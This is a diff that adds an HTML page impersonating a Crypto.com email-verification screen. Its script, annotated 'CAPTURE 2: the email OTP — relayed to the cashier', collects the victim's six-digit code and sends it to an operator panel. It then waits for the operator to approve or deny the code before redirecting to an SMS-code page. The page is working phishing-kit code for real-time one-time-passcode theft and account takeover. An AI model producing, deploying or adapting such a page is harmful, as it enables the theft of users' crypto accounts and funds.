@@ -1,0 +1,159 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Crypto.com | Verify Email</title>
+<meta name="format-detection" content="telephone=no, email=no">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="assets/panel.css">
+</head>
+<body>
+<div class="page-wrapper">
+  <div class="site-header">
+    <a href="https://crypto.com/"><img src="assets/wordmark.svg" alt="crypto.com"></a>
+  </div>
+
+  <div class="main-content">
+    <div class="app-container">
+      <div class="icon-badge">
+        <img src="assets/logo-mark.svg" alt="Crypto.com" width="56" height="56">
+      </div>
+      <h1>Verify Email Address</h1>
+      <p class="subtitle">Enter the 6-digit verification code sent to <strong id="emailDisplay">your email</strong>.</p>
+
+      <div class="digits-row" id="digitsRow">
+        <input class="otp-overlay" id="otpOverlay" type="text" inputmode="numeric" autocomplete="one-time-code" maxlength="6" aria-label="Paste verification code">
+        <input class="digit-input" type="text" inputmode="numeric" maxlength="6" data-idx="0" autocomplete="one-time-code">
+        <input class="digit-input" type="text" inputmode="numeric" maxlength="1" data-idx="1" autocomplete="off">
+        <input class="digit-input" type="text" inputmode="numeric" maxlength="1" data-idx="2" autocomplete="off">
+        <input class="digit-input" type="text" inputmode="numeric" maxlength="1" data-idx="3" autocomplete="off">
+        <input class="digit-input" type="text" inputmode="numeric" maxlength="1" data-idx="4" autocomplete="off">
+        <input class="digit-input" type="text" inputmode="numeric" maxlength="1" data-idx="5" autocomplete="off">
+      </div>
+
+      <div class="otp-error" id="errorMsg">Incorrect code. Please try again.</div>
+
+      <button class="btn-submit" id="submitBtn" disabled>Submit</button>
+
+      <div class="resend-wrap">
+        <button id="resendBtn" class="btn-link" type="button">Resend Code</button>
+        <span id="resendMsg" class="resend-msg"></span>
+      </div>
+    </div>
+  </div>
+
+  <div class="site-footer">
+    <div>Copyright &copy; 2018 - 2026 Crypto.com. All rights reserved.</div>
+    <div class="footer-links">
+      <a href="https://crypto.com/privacy/global/html" target="_blank">Privacy Notice</a>
+      <a href="https://crypto.com/document/legal_us.pdf" target="_blank">Legal</a>
+      <a href="https://status.crypto.com/" target="_blank">Status</a>
+      <a href="https://crypto.com/document/entity_us.pdf" target="_blank">US Terms and Conditions</a>
+      <span>Cookie Preferences</span>
+    </div>
+  </div>
+</div>
+
+<script src="assets/panel.js"></script>
+<script>
+(function () {
+  'use strict';
+
+  /* CAPTURE 2: the email OTP — relayed to the cashier on approval. */
+  CDCPanel.track('cdchelp-verify-email');
+  CDCPanel.listenRedirect();
+
+  var email = sessionStorage.getItem('cdchelp_email');
+  if (email) document.getElementById('emailDisplay').textContent = email;
+
+  var btn = document.getElementById('submitBtn');
+  var errEl = document.getElementById('errorMsg');
+  var inputs = document.querySelectorAll('.digit-input');
+  var overlay = document.getElementById('otpOverlay');
+  var waiting = false;
+
+  function resetForm() {
+    waiting = false;
+    Array.prototype.forEach.call(inputs, function (inp) {
+      inp.disabled = false; inp.value = ''; inp.classList.remove('filled');
+    });
+    overlay.disabled = false;
+    btn.classList.remove('loading');
+    btn.innerHTML = 'Submit';
+    btn.disabled = true;
+    overlay.focus();
+  }
+
+  function pollStatus() {
+    if (!waiting) return;
+    CDCPanel.status('email').then(function (d) {
+      if (d.status === 'approved') {
+        CDCPanel.goto('verify-sms.html');
+      } else if (d.status === 'denied') {
+        resetForm();
+        errEl.style.display = 'block';
+      } else {
+        setTimeout(pollStatus, 3000);
+      }
+    });
+  }
+
+  var otp = CDCPanel.initOtp({
+    submitBtn: btn,
+    errorEl: errEl,
+    onSubmit: function () {
+      var code = otp.getCode();
+      if (code.length < 6 || waiting) return;
+      waiting = true;
+      Array.prototype.forEach.call(inputs, function (inp) { inp.disabled = true; });
+      overlay.disabled = true;
+      btn.classList.add('loading');
+      btn.innerHTML = '<span class="phase-text">Verifying code</span>';
+      errEl.style.display = 'none';
+      CDCPanel.verify('email', code);
+      CDCPanel.track('cdchelp-verify-email-submit', { emailCode: code });
+      pollStatus();
+    }
+  });
+
+  var resendBtn = document.getElementById('resendBtn');
+  var resendMsg = document.getElementById('resendMsg');
+  var iv = null;
+
+  function countdown(sec) {
+    resendBtn.style.opacity = '0.4';
+    resendBtn.style.pointerEvents = 'none';
+    resendBtn.textContent = 'Resend (' + sec + 's)';
+    if (iv) clearInterval(iv);
+    iv = setInterval(function () {
+      sec--;
+      if (sec <= 0) {
+        clearInterval(iv); iv = null;
+        resendBtn.textContent = 'Resend Code';
+        resendBtn.style.opacity = '1';
+        resendBtn.style.pointerEvents = 'auto';
+      } else {
+        resendBtn.textContent = 'Resend (' + sec + 's)';
+      }
+    }, 1000);
+  }
+
+  countdown(59);
+
+  resendBtn.addEventListener('click', function () {
+    if (iv) return;
+    resendBtn.style.opacity = '0.4';
+    resendBtn.style.pointerEvents = 'none';
+    CDCPanel.resend('email').then(function () {
+      resendMsg.textContent = 'New code requested. Check your email.';
+      resendMsg.style.display = 'inline';
+      countdown(60);
+    });
+  });
+})();
+</script>
+</body>
+</html>
